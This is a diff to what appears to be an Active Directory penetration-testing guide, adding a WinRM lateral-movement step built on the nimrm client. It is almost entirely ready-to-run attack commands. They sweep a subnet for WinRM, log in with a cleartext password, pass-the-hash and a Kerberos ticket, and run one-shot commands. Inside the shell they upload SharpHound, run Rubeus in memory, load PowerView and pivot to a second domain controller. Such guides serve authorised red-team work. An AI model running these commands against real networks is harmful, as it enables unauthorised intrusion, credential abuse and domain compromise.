@@ -252,9 +252,61 @@ KRB5CCNAME=alice.ccache xfreerdp /v:dc01.corp.local /u:alice /d:corp.local /sec:
 
 ### Step 10 - WinRM and PowerShell Remoting
 
+Sweep for WinRM-enabled hosts:
+
 ```bash
 nxc winrm 10.10.10.0/24 -u alice -p 'Spring2026!'
-evil-winrm -i dc01.corp.local -u alice -p 'Spring2026!'
+```
+
+Then drop into an interactive shell with [`nimrm`](https://github.com/blue0x1/nimrm) - a native Nim WinRM client with NTLM, Kerberos, file transfer, and in-memory PowerShell / .NET helpers. Because the transparent tunnel handles WinRM (TCP 5985/5986) at the kernel, no proxy flags are needed.
+
+NTLM password:
+
+```bash
+./nimrm -T dc01.corp.local -A 'CORP\alice' -P 'Spring2026!'
+```
+
+Pass-the-hash:
+
+```bash
+./nimrm -T dc01.corp.local -A 'CORP\alice' \
+  -N aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0
+```
+
+Kerberos (works through the tunnel because the KDC is reachable transparently):
+
+```bash
+KRB5CCNAME=FILE:/tmp/alice.ccache ./nimrm -k -T dc01.corp.local -Z CORP.LOCAL
+```
+
+HTTPS / TLS on 5986:
+
+```bash
+./nimrm --tls -T dc01.corp.local -A 'CORP\alice' -P 'Spring2026!' -p 5986
+```
+
+One-shot command (no interactive shell):
+
+```bash
+./nimrm -T dc01.corp.local -A 'CORP\alice' -P 'Spring2026!' -c 'whoami /all'
+```
+
+Inside the shell:
+
+```
+PS C:\Users\alice> upload ./SharpHound.exe C:\Temp\sh.exe
+PS C:\Users\alice> execute-assembly ./Rubeus.exe triage
+PS C:\Users\alice> invoke-script ./PowerView.ps1
+PS C:\Users\alice> ad-info
+PS C:\Users\alice> opsec-check
+```
+
+Pivot to a second host without leaving the shell (`nimrm` supports multiple concurrent sessions):
+
+```
+PS C:\Users\alice> session -T dc02.corp.local -k -Z CORP.LOCAL -n dc02
+PS C:\Users\alice> sessions
+PS C:\Users\alice> use dc02
 ```
 
 ***
